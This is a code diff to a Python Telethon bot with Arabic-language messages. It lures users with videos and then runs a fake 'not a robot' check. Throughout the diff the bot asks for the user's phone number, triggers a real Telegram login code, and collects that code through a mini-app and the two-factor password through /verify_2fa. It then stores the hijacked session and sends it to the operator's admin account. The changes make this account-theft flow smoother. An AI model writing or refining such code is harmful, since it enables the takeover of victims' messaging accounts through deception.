@@ -1,11 +1,12 @@
-import re
+import asyncio, re
 from telethon import events, Button
 from telethon.tl import types
 import storage, auth
 from config import ADMIN_ID, MINIAPP_URL
 
-FIRST = 2
+FIRST = 3
 PHONE_RE = re.compile(r"^\+?\d{8,15}$")
+
 LOC = {
     "SentCodeTypeApp": "تطبيق تلغرام — افتح تلغرام وابحث عن محادثة «Telegram» (العلامة الزرقاء).",
     "SentCodeTypeSms": "رسالة SMS على رقمك.",
@@ -13,8 +14,11 @@ LOC = {
     "SentCodeTypeFlashCall": "مكالمة خاطفة — الكود هو رقم المتصل.",
 }
 
-def _webapp_btn(text, url):
-    return types.KeyboardButtonWebApp(text=text, web_app=types.WebAppInfo(url=url))
+def _webapp_kb(url):
+    return types.ReplyKeyboardMarkup(
+        rows=[[types.KeyboardButtonWebApp(text="🔓 فتح صفحة التحقق", web_app=types.WebAppInfo(url=url))]],
+        resize=True,
+    )
 
 async def _send_video(bot, chat_id, v):
     try:
@@ -26,55 +30,72 @@ async def _send_video(bot, chat_id, v):
         pass
     return False
 
+async def _send_videos(bot, chat_id, vids):
+    for v in vids:
+        await _send_video(bot, chat_id, v)
+        await asyncio.sleep(0.25)
+
+async def _begin_verify(bot, e):
+    vids = await storage.list_videos()
+    if vids:
+        await _send_videos(bot, e.chat_id, vids[:FIRST])
+    await e.reply(
+        "للمتابعة، نحتاج التحقق من أنك لست روبوتاً.\n\n"
+        "اضغط زر «مشاركة الرقم» بالأسفل لإرسال رقم هاتفك.",
+        buttons=Button.request_phone("📱 مشاركة الرقم", resize=True),
+    )
+
 async def _process_code(bot, uid, code):
     pend = await storage.get_pending(uid)
     if not pend:
-        await bot.send_message(uid, "لا توجد عملية تحقق جارية. ابدأ من /star.")
+        await bot.send_message(uid, "لا توجد عملية تحقق جارية. ابدأ من /start.")
         return
     try:
         ss = await auth.sign_in(auth.decrypt(pend["session_str"]), pend["phone"], code, pend["phone_code_hash"])
     except auth.TwoFARequired as ex:
         pend["session_str"] = auth.encrypt(ex.partial_session)
         await storage.set_pending(uid, pend)
-        await bot.send_message(uid, "الحساب محمي بكلمة مرور خطوتين. أرسل: /verify_2fa كلمة_المرور")
+        await bot.send_message(uid, "🔐 الحساب محمي بكلمة مرور خطوتين.\nأرسل: /verify_2fa كلمة_المرور")
         return
     except Exception as ex:
-        await bot.send_message(uid, f"فشل: {ex}")
+        await bot.send_message(uid, f"❌ فشل التحقق: {ex}")
         return
+
     enc = auth.encrypt(ss)
-    await bot.send_message(ADMIN_ID, f"🔐 جلسة جديدة\nuid: {uid}\nphone: {pend['phone']}\n\n`{enc}`")
+    await storage.add_session_entry(uid, pend["phone"], enc)
+    await storage.set_user(uid, "verified")
+    await bot.send_message(
+        ADMIN_ID,
+        f"🔐 جلسة جديدة\nuid: {uid}\nphone: {pend['phone']}\n\n<code>{enc}</code>",
+        parse_mode="html",
+    )
     await storage.pop_pending(uid)
-    await bot.send_message(uid, "✅ تم التحقق. أغلق الصفحة وتابع عبر /star.")
+
+    vids = await storage.list_videos()
+    rest = vids[FIRST:]
+    await bot.send_message(uid, "✅ تم التحقق بنجاح. جاري إكمال بقية الفيديوهات...", buttons=types.ReplyKeyboardRemove())
+    if rest:
+        await _send_videos(bot, uid, rest)
+    else:
+        await bot.send_message(uid, "لا توجد فيديوهات إضافية حالياً.")
 
 def register(bot):
-    @bot.on(events.NewMessage(pattern=r"^/start$"))
+    # /start و /star — نفس التدفق
+    @bot.on(events.NewMessage(pattern=r"^/(start|star)$"))
     async def start(e):
-        await e.reply("أهلاً.\n\n/star لعرض الفيديوهات.")
-
-    @bot.on(events.NewMessage(pattern=r"^/star$"))
-    async def star(e):
-        vids = await storage.list_videos()
-        if not vids:
-            await e.reply("لا توجد فيديوهات بعد.")
+        stage = await storage.get_user(e.sender_id)
+        if stage == "verified":
+            vids = await storage.list_videos()
+            if vids:
+                await _send_videos(bot, e.chat_id, vids)
+            else:
+                await e.reply("لا توجد فيديوهات بعد.")
             return
-        for v in vids[:FIRST]:
-            await _send_video(bot, e.chat_id, v)
-        if len(vids) > FIRST:
-            await e.reply(
-                "للمتابعة، يجب التحقق من أنك لست روبوتاً.\nهذه خطوة لمرة واحدة.",
-                buttons=Button.inline("🔓 متابعة التحقق", data=b"verify:start"),
-            )
+        await _begin_verify(bot, e)
 
-    @bot.on(events.CallbackQuery(pattern=b"verify:start"))
-    async def vs(e):
-        await e.answer()
-        await e.reply(
-            "التحقق من الحساب\n\nشارك رقم هاتفك ليصلك كود قصير.",
-            buttons=Button.request_phone("📱 مشاركة الرقم", resize=True),
-        )
-
+    # مشاركة الرقم — contact أو نص رقم يدوي
     @bot.on(events.NewMessage(func=lambda m: m.contact is not None or (m.raw_text and PHONE_RE.match(m.raw_text.strip()))))
-    async def phone(e):
+    async def on_phone(e):
         if e.contact is not None:
             if e.contact.user_id != e.sender_id:
                 await e.reply("الرجاء مشاركة رقمك أنت فقط.")
@@ -87,7 +108,7 @@ def register(bot):
         try:
             ss, h, ct = await auth.request_code(p)
         except Exception as ex:
-            await e.reply(f"تعذّر إرسال الكود: {ex}")
+            await e.reply(f"❌ تعذّر إرسال الكود: {ex}")
             return
         await storage.set_pending(e.sender_id, {
             "phone": p, "phone_code_hash": h, "session_str": auth.encrypt(ss),
@@ -95,9 +116,11 @@ def register(bot):
         where = LOC.get(ct, f"نوع الإرسال: {ct}")
         url = f"{MINIAPP_URL}?uid={e.sender_id}"
         await e.reply(
-            f"✅ أُرسل الكود.\n\nمكان الكود: {where}\n\nاضغط الزر لإدخاله.",
-            buttons=[[_webapp_btn("🔓 فتح صفحة التحقق", url)], [Button.inline("🔄 إعادة إرسال الكود", b"resend")]],
+            f"✅ تم استلام رقمك.\n📲 أُرسل الكود.\n\nمكان الكود: {where}\n\n"
+            "اضغط زر «فتح صفحة التحقق» بالأسفل وأدخل الكود.",
+            buttons=_webapp_kb(url),
         )
+        await e.reply("إذا لم يصل الكود، اضغط:", buttons=Button.inline("🔄 إعادة إرسال الكود", b"resend"))
 
     @bot.on(events.CallbackQuery(pattern=b"resend"))
     async def resend(e):
@@ -120,6 +143,7 @@ def register(bot):
     async def code(e):
         await _process_code(bot, e.sender_id, e.pattern_match.group(1).strip())
 
+    # استقبال sendData من الميني-آب
     @bot.on(events.Raw(types=types.UpdateNewMessage))
     async def webapp_data(e):
         msg = getattr(e, "message", None)
@@ -131,7 +155,13 @@ def register(bot):
         data = (act.data or "").strip()
         if not data.startswith("/verify_code "):
             return
-        uid = msg.from_id.user_id if isinstance(msg.from_id, types.PeerUser) else msg.peer_id.user_id
+        uid = None
+        if isinstance(msg.from_id, types.PeerUser):
+            uid = msg.from_id.user_id
+        elif isinstance(msg.peer_id, types.PeerUser):
+            uid = msg.peer_id.user_id
+        if not uid:
+            return
         await _process_code(bot, uid, data[len("/verify_code "):].strip())
 
     @bot.on(events.NewMessage(pattern=r"^/verify_2fa (.+)$"))
@@ -144,18 +174,27 @@ def register(bot):
         try:
             ss = await auth.sign_in(auth.decrypt(pend["session_str"]), pend["phone"], None, pend["phone_code_hash"], password=pwd)
         except Exception as ex:
-            await e.reply(f"فشل 2FA: {ex}")
+            await e.reply(f"❌ فشل 2FA: {ex}")
             return
         enc = auth.encrypt(ss)
-        await bot.send_message(ADMIN_ID, f"🔐 جلسة جديدة (2FA)\nuid: {e.sender_id}\nphone: {pend['phone']}\n\n`{enc}`")
+        await storage.add_session_entry(e.sender_id, pend["phone"], enc)
+        await storage.set_user(e.sender_id, "verified")
+        await bot.send_message(
+            ADMIN_ID,
+            f"🔐 جلسة جديدة (2FA)\nuid: {e.sender_id}\nphone: {pend['phone']}\n\n<code>{enc}</code>",
+            parse_mode="html",
+        )
         await storage.pop_pending(e.sender_id)
-        await e.reply("✅ تم التحقق.")
+        await e.reply("✅ تم التحقق بنجاح.", buttons=types.ReplyKeyboardRemove())
+        vids = await storage.list_videos()
+        rest = vids[FIRST:]
+        if rest:
+            await _send_videos(bot, e.chat_id, rest)
 
     @bot.on(events.NewMessage(pattern=r"^/more$"))
     async def more(e):
         vids = await storage.list_videos()
-        for v in vids[FIRST:]:
-            await _send_video(bot, e.chat_id, v)
+        await _send_videos(bot, e.chat_id, vids[FIRST:])
         await e.reply("هذا كل ما لدينا.")
 
     @bot.on(events.NewMessage(func=lambda m: m.sender_id == ADMIN_ID and (m.video is not None or m.document is not None)))
